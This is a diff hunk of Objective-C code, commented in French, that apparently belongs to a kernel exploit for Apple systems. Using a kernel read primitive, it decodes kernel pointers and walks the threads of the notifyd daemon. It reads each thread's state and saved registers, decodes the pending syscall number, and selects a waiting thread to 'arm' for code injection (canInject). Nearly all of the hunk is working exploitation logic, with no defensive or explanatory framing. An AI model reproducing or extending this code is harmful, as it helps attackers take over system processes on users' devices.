@@ -2286,94 +2286,98 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // notifyd a deux fils : le premier dans sigsuspend (410), le
             // second dans kevent64 (368).  On prend le second et on verifie
             // son etat ET son appel systeme.
+            // ---------- 2) le premier fil eligible ----------
+            // On essaie le premier fil de la liste, puis le second.  Un fil
+            // eligible est en attente (etat 0x01) et pas en cours d'execution
+            // (0x04), et son appel systeme n'est pas sigsuspend (410).
             uint64_t bU = 0, bTh = 0, bSaved = 0;
             uint32_t bState = 0;
             int bSys = -999;
             if (ok && dp && safe(dp)) {
+                uint64_t cand[2];
+                memset(cand, 0, sizeof(cand));
                 uint64_t headRaw = 0;
                 if (sR(dp + uhead, &headRaw, 8) == KRWStatusOK) {
                     s42++;
-                    uint64_t u0 = dec39(headRaw);
+                    cand[0] = dec39(headRaw);
                     uint64_t nxRaw = 0;
-                    if (safe(u0) && u0 != 0 &&
-                        sR(u0 + 0x118, &nxRaw, 8) == KRWStatusOK) {
+                    if (safe(cand[0]) && cand[0] != 0 &&
+                        sR(cand[0] + 0x118, &nxRaw, 8) == KRWStatusOK) {
                         s42++;
-                        uint64_t u1 = dec39(nxRaw);
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S42_FIL0 u0=%#llx u1=%#llx ops=%d", u0, u1,
-                            s42]];
-                        if (safe(u1) && u1 != 0 && u1 != u0) {
-                            bU = u1;
-                            bTh = u1 - 0x5d0;
-                            // l'etat du fil, avec reessais : notifyd est
-                            // tres sollicite et son fil se reveille
-                            // souvent (etat 0x4 = en cours d'execution)
-                            uint32_t stRaw = 0;
-                            for (int t = 0; t < 5; t++) {
-                                if (sR(bTh + 0x1f0, &stRaw, 4) ==
-                                    KRWStatusOK) {
-                                    s42++;
-                                    bState = stRaw;
-                                    if ((bState & 0x01) != 0 &&
-                                        (bState & 0x04) == 0) {
-                                        break;
-                                    }
-                                }
-                                usleep(200000);
-                            }
-                            // le pointeur d'etat sauvegarde, lu apres :
-                            // l'etat doit etre celui du fil qu'on arme
-                            uint64_t svRaw = 0;
-                            if (sR(bTh + 0x108, &svRaw, 8) ==
-                                KRWStatusOK) {
-                                s42++;
-                                bSaved = dec39(svRaw);
-                            }
-                            // le pc sauvegarde, puis le numero d'appel
-                            // systeme (lecture de NOTRE memoire : gratuit,
-                            // le cache partage est a la meme adresse)
-                            uint64_t pc = 0;
-                            if (safe(bSaved) &&
-                                sR(bSaved + 0x108, &pc, 8) ==
-                                KRWStatusOK) {
-                                s42++;
-                                pc &= 0x7fffffffffULL;
-                                uint64_t w = 0;
-                                vm_size_t got = 0;
-                                if (pc > 16 &&
-                                    vm_read_overwrite(mach_task_self(),
-                                        (vm_address_t)(pc - 8), 8,
-                                        (vm_offset_t)&w, &got) ==
-                                        KERN_SUCCESS) {
-                                    uint32_t w0 =
-                                        (uint32_t)(w & 0xffffffffULL);
-                                    uint32_t w1 =
-                                        (uint32_t)((w >> 32) &
-                                                   0xffffffffULL);
-                                    if (w1 == 0xd4001001U) {
-                                        if ((w0 & 0xffe0001f) ==
-                                            0xd2800010) {
-                                            bSys = (int)((w0 >> 5) &
-                                                0xffff);
-                                        } else if ((w0 & 0xffe0001f) ==
-                                                   0x92800010) {
-                                            bSys = -(((int)((w0 >> 5) &
-                                                0xffff)) + 1);
-                                        } else {
-                                            bSys = -1;
-                                        }
-                                    } else {
-                                        bSys = -2;
-                                    }
-                                }
-                            }
-                        }
+                        cand[1] = dec39(nxRaw);
                     }
                 }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_FILS u0=%#llx u1=%#llx ops=%d", cand[0],
+                    cand[1], s42]];
+                for (int c = 0; c < 2 && bU == 0; c++) {
+                    uint64_t u = cand[c];
+                    if (!safe(u) || u == 0) continue;
+                    uint64_t th = u - 0x5d0;
+                    // l'etat du fil, avec reessais : un daemon tres
+                    // sollicite se reveille souvent (0x4 = en cours)
+                    uint32_t stRaw = 0;
+                    uint32_t st = 0;
+                    for (int t = 0; t < 5; t++) {
+                        if (sR(th + 0x1f0, &stRaw, 4) == KRWStatusOK) {
+                            s42++;
+                            st = stRaw;
+                            if ((st & 0x01) != 0 && (st & 0x04) == 0) {
+                                break;
+                            }
+                        }
+                        usleep(200000);
+                    }
+                    if ((st & 0x01) == 0 || (st & 0x04) != 0) continue;
+                    // le pointeur d'etat sauvegarde
+                    uint64_t svRaw = 0;
+                    if (sR(th + 0x108, &svRaw, 8) != KRWStatusOK) {
+                        continue;
+                    }
+                    s42++;
+                    uint64_t sv = dec39(svRaw);
+                    if (!safe(sv)) continue;
+                    // le pc sauvegarde, puis le numero d'appel systeme :
+                    // la lecture de NOTRE memoire est gratuite (le cache
+                    // partage est a la meme adresse dans les deux processus)
+                    uint64_t pc = 0;
+                    if (sR(sv + 0x108, &pc, 8) != KRWStatusOK) continue;
+                    s42++;
+                    pc &= 0x7fffffffffULL;
+                    int sysno = -999;
+                    uint64_t w = 0;
+                    vm_size_t got = 0;
+                    if (pc > 16 &&
+                        vm_read_overwrite(mach_task_self(),
+                            (vm_address_t)(pc - 8), 8, (vm_offset_t)&w,
+                            &got) == KERN_SUCCESS) {
+                        uint32_t w0 = (uint32_t)(w & 0xffffffffULL);
+                        uint32_t w1 =
+                            (uint32_t)((w >> 32) & 0xffffffffULL);
+                        if (w1 == 0xd4001001U) {
+                            if ((w0 & 0xffe0001f) == 0xd2800010) {
+                                sysno = (int)((w0 >> 5) & 0xffff);
+                            } else if ((w0 & 0xffe0001f) == 0x92800010) {
+                                sysno = -(((int)((w0 >> 5) & 0xffff)) + 1);
+                            } else {
+                                sysno = -1;
+                            }
+                        } else {
+                            sysno = -2;
+                        }
+                    }
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_FIL n=%d u=%#llx th=%#llx etat=%#x "
+                        @"saved=%#llx syscall=%d ops=%d", c, u, th, st,
+                        sv, sysno, s42]];
+                    if (sysno == 410 || sysno == -999) continue;
+                    bU = u;
+                    bTh = th;
+                    bSaved = sv;
+                    bState = st;
+                    bSys = sysno;
+                }
             }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S42_FIL1 u=%#llx th=%#llx etat=%#x saved=%#llx "
-                @"syscall=%d ops=%d", bU, bTh, bState, bSaved, bSys, s42]];
             BOOL canInject = (bU != 0 && safe(bSaved) &&
                               (bState & 0x01) != 0 && (bState & 0x04) == 0 &&
                               bSys != 410 && bSys != -999);
